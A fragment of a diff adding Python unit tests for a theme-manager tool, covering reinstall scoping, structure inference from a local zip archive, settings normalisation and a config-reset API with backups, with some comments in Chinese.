+        (self.themes / "theme.css").write_bytes(self.old_css)
+        (self.themes / "docs").mkdir()
+        (self.themes / "docs" / "demo.html").write_bytes(old_html)
+        blobs = {"theme.css": tm.git_blob_sha(self.old_css),
+                 "docs/demo.html": tm.git_blob_sha(new_html)}
+        raw = {"https://raw.githubusercontent.com/example/sample/main/docs/demo.html": new_html}
+        with mock.patch.object(tm, "fetch_latest_release", return_value={
+            "release": None, "source": "api", "no_release": True, "not_modified": False,
+        }), mock.patch.object(tm, "fetch_git_tree", return_value={
+            "files": sorted(blobs), "blobs": blobs, "anchor": "n" * 40,
+            "etag": "", "not_modified": False,
+        }), mock.patch.object(tm, "download_bytes", side_effect=lambda url: raw[url]):
+            rc, result = self.install(cfg)
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertEqual((self.themes / "docs" / "demo.html").read_bytes(), old_html)
+        self.assertEqual((self.themes / "theme.css").read_bytes(), self.old_css)
+        self.assertEqual((self.themes / "docs" / "demo.html").read_bytes(), old_html)
+
     def test_clean_reinstall_scopes_strictly_to_recorded_files(self):
         self.seed_matched()
         (self.themes / "theme.css").write_bytes(b"LOCAL-EDIT")      # 自定义
@@ -1253,6 +1764,22 @@ class RescanOnlineInferenceTests(unittest.TestCase):
             patch.start()
             self.addCleanup(patch.stop)
 
+    def test_infer_from_local_zip_archive_strips_top_dir(self):
+        # 本地已有归档时的结构推断（rescan/add 的离线分支）：走 archive_logical_files
+        # + infer_cfg_from_paths，逻辑路径必须剥离顶层目录
+        self.rd.mkdir(parents=True)
+        (self.rd / "zips" / "v1").mkdir(parents=True)
+        with zipfile.ZipFile(self.rd / "zips" / "v1" / "theme.zip", "w") as zf:
+            zf.writestr("sample-1.0/phycat.css", "body{}")
+            zf.writestr("sample-1.0/phycat/font.woff2", b"FONT")
+        with contextlib.redirect_stdout(io.StringIO()):
+            files, tag = tm.infer_cfg_from_local(copy.deepcopy(self.cfg), log=quiet)
+        self.assertEqual(files, ["phycat.css", "phycat/font.woff2"])
+        self.assertEqual(tag, "v1")
+        cfg = json.loads(self.config.read_text(encoding="utf-8"))["repos"]["sample"]
+        self.assertEqual(cfg["css_dir"], "")
+        self.assertEqual(cfg["assets_dirs"], ["phycat"])
+
     def test_rescan_infers_structure_from_source_tree(self):
         blobs = {"theme.css": tm.git_blob_sha(b"body {}")}
         with mock.patch.object(tm, "fetch_latest_release", return_value={
@@ -1294,7 +1821,7 @@ class ConfigGenerationTests(unittest.TestCase):
             path = Path(tmp) / "repos.json"
             with mock.patch.object(tm, "CONFIG_PATH", path):
                 data = tm.load_config()
-            self.assertEqual(data, {"settings": {"keep_zips": 2}, "repos": {}})
+            self.assertEqual(data, {"settings": dict(tm.DEFAULT_SETTINGS), "repos": {}})
             self.assertFalse(path.exists())
 
     def test_console_startup_generates_default_registry(self):
@@ -1305,12 +1832,121 @@ class ConfigGenerationTests(unittest.TestCase):
                 tm.ensure_default_config()
                 self.assertTrue(path.is_file())
                 self.assertEqual(json.loads(path.read_text(encoding="utf-8")),
-                                 {"settings": {"keep_zips": 2}, "repos": {}})
+                                 {"settings": dict(tm.DEFAULT_SETTINGS), "repos": {}})
                 path.write_text('{"settings": {"keep_zips": 9}, "repos": {}}',
                                 encoding="utf-8")
                 tm.ensure_default_config()
                 self.assertEqual(
                     json.loads(path.read_text(encoding="utf-8"))["settings"]["keep_zips"], 9)
+
+    def test_settings_api_persists_scan_scope_and_rejects_unknown(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "repos.json"
+            path.write_text(json.dumps({"settings": {"keep_zips": 2, "scan_scope": "themes"},
+                                        "repos": {"sample": {"id": "sample"}}}),
+                            encoding="utf-8")
+            with mock.patch.object(tm, "CONFIG_PATH", path):
+                handler = tm.UiHandler.__new__(tm.UiHandler)
+                handler.path = "/api/settings"
+                handler._guard_mutation = mock.Mock(return_value=True)
+                handler._read_json = mock.Mock(return_value={"scan_scope": "all"})
+                handler._json = mock.Mock()
+                handler.do_POST()
+                self.assertEqual(handler._json.call_args[0][0]["scan_scope"], "all")
+                data = json.loads(path.read_text(encoding="utf-8"))
+                self.assertEqual(data["settings"]["scan_scope"], "all")
+                self.assertEqual(data["settings"]["keep_zips"], 2)  # 其他设置不动
+                self.assertIn("sample", data["repos"])             # 仓库注册不动
+
+                handler._json.reset_mock()
+                handler._read_json = mock.Mock(return_value={"scan_scope": "install_set"})
+                handler.do_POST()
+                self.assertEqual(handler._json.call_args[0][1], 400)
+                self.assertEqual(
+                    json.loads(path.read_text(encoding="utf-8"))["settings"]["scan_scope"], "all")
+
+                # 空 body：只回报当前值，不产生一次无意义的落盘
+                handler._json.reset_mock()
+                handler._read_json = mock.Mock(return_value={})
+                with mock.patch.object(tm, "save_config") as save:
+                    handler.do_POST()
+                save.assert_not_called()
+                self.assertEqual(handler._json.call_args[0][0]["scan_scope"], "all")
+
+    def test_load_config_normalizes_settings_and_keeps_repos(self):
+        # settings 缺失/不是对象/scan_scope 非法 → 回落到默认值，仓库注册原样保留
+        for bad in (None, [], "all", {"scan_scope": "install_set"}, {"scan_scope": 1}):
+            with self.subTest(settings=bad), tempfile.TemporaryDirectory() as tmp:
+                path = Path(tmp) / "repos.json"
+                payload = {"repos": {"sample": {"id": "sample"}}}
+                if bad is not None:
+                    payload["settings"] = bad
+                path.write_text(json.dumps(payload), encoding="utf-8")
+                with mock.patch.object(tm, "CONFIG_PATH", path):
+                    data = tm.load_config()
+                self.assertEqual(data["settings"], dict(tm.DEFAULT_SETTINGS))
+                self.assertEqual(list(data["repos"]), ["sample"])
+
+    def test_load_config_rejects_non_object_root(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "repos.json"
+            path.write_text("[]", encoding="utf-8")
+            with mock.patch.object(tm, "CONFIG_PATH", path):
+                with self.assertRaises(RuntimeError) as ctx:
+                    tm.load_config()
+            self.assertIn(path.name, str(ctx.exception))
+
+    def test_reset_config_backs_up_and_can_keep_repos(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "repos.json"
+            path.write_text(json.dumps({"settings": {"keep_zips": 9, "scan_scope": "all",
+                                                     "lang": "zh-CN"},
+                                        "repos": {"sample": {"id": "sample"}}}),
+                            encoding="utf-8")
+            with mock.patch.object(tm, "CONFIG_PATH", path):
+                result = tm.reset_config("settings")
+            self.assertEqual(result["mode"], "settings")
+            self.assertTrue(result["repos_kept"])
+            backup = Path(result["backup"])
+            self.assertTrue(backup.is_file())
+            self.assertEqual(json.loads(backup.read_text(encoding="utf-8"))["settings"]["keep_zips"], 9)
+            after = json.loads(path.read_text(encoding="utf-8"))
+            # 语言是界面偏好：重置安装/安全设置时保留，否则下次启动会回落到系统语言
+            self.assertEqual(after["settings"], dict(tm.DEFAULT_SETTINGS, lang="zh-CN"))
+            self.assertIn("sample", after["repos"])  # 仓库注册保留
+
+    def test_reset_config_falls_back_to_full_when_unparsable(self):
+        # 手工改坏的 repos.json：settings 模式无法保留注册，退化为整份默认，但原件照样备份
+        with tempfile.TemporaryDirectory() as tmp:
+            path = Path(tmp) / "repos.json"
+            path.write_text('{"settings": {"keep_zips": 2}, "repos": {', encoding="utf-8")
+            with mock.patch.object(tm, "CONFIG_PATH", path):
+                result = tm.reset_config("settings")
+            self.assertEqual(result["mode"], "full")
+            self.assertFalse(result["repos_kept"])
+            self.assertTrue(Path(result["backup"]).is_file())
+            self.assertEqual(json.loads(path.read_text(encoding="utf-8")),
+                             {"settings": dict(tm.DEFAULT_SETTINGS), "repos": {}})
+
+    def test_reset_config_api_validates_mode_and_returns_result(self):
+        handler = tm.UiHandler.__new__(tm.UiHandler)
+        handler.path = "/api/config/reset"
+        handler._guard_mutation = mock.Mock(return_value=True)
+        handler._read_json = mock.Mock(return_value={"mode": "full"})
+        handler._json = mock.Mock()
+        with mock.patch.object(tm, "reset_config",
+                               return_value={"ok": True, "mode": "full",
+                                             "backup": "", "repos_kept": False}) as reset:
+            handler.do_POST()
+            reset.assert_called_once_with("full")
+        self.assertTrue(handler._json.call_args[0][0]["ok"])
+        for mode in ("everything", "", 1, None):
+            handler._json.reset_mock()
+            handler._read_json = mock.Mock(return_value={"mode": mode})
+            with mock.patch.object(tm, "reset_config") as reset:
+                handler.do_POST()
+                reset.assert_not_called()
+            self.assertEqual(handler._json.call_args[0][1], 400)
 
 
 if __name__ == "__main__":
